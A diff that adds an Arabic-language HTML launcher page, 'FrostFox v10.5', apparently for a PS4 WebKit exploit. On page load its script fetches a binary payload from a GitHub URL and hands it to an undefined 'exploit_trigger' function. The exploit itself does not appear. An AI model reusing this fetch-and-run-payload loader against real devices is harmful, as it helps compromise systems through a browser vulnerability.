@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>❄️ FrostFox v10.5</title>
+    <style>
+        body {
+            background: #0a0a0a;
+            color: #00ffff;
+            font-family: 'Courier New', monospace;
+            text-align: center;
+            padding: 50px;
+        }
+        .loader {
+            border: 8px solid #1a1a1a;
+            border-top: 8px solid #ff0000;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+            margin: 50px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .status {
+            color: #ff4444;
+            font-size: 1.5em;
+            margin-top: 20px;
+        }
+        .success {
+            color: #00ff88;
+        }
+    </style>
+</head>
+<body>
+    <h1>❄️ FrostFox v10.5</h1>
+    <div class="loader"></div>
+    <div id="status" class="status">⏳ جاري تحميل الإكسبلويت...</div>
+
+    <script>
+        // رابط الملف الخام من مستودعك
+        const PAYLOAD_URL = 'https://raw.githubusercontent.com/omarahmedfi947-oss/Frostfox/main/frostfox.bin';
+
+        async function loadExploit() {
+            try {
+                const response = await fetch(PAYLOAD_URL);
+                if (!response.ok) throw new Error(`HTTP ${response.status}`);
+
+                const buffer = await response.arrayBuffer();
+                const data = new Uint8Array(buffer);
+
+                // تحديث واجهة المستخدم
+                document.getElementById('status').innerHTML =
+                    `✅ <span class="success">تم التحميل بنجاح!</span><br>الحجم: ${data.length} بايت`;
+
+                // 🔥 هنا يتم تشغيل الإكسبلويت على PS4
+                // (سيتم تفعيله عبر ثغرة WebKit في المتصفح)
+                if (typeof exploit_trigger === 'function') {
+                    exploit_trigger(data.buffer);
+                    document.getElementById('status').innerHTML += '<br>🚀 تم تشغيل الإكسبلويت!';
+                } else {
+                    // في بيئة الاختبار (غير PS4)
+                    console.log('FrostFox Payload:', data);
+                    document.getElementById('status').innerHTML +=
+                        '<br>🧪 وضع الاختبار: تم تحميل الـ Payload بنجاح';
+                }
+
+            } catch (error) {
+                document.getElementById('status').innerHTML =
+                    `❌ خطأ: ${error.message}<br>تأكد من وجود الملف في المستودع`;
+                console.error('FrostFox Error:', error);
+            }
+        }
+
+        // تشغيل التحميل فوراً
+        loadExploit();
+    </script>
+</body>
+</html>
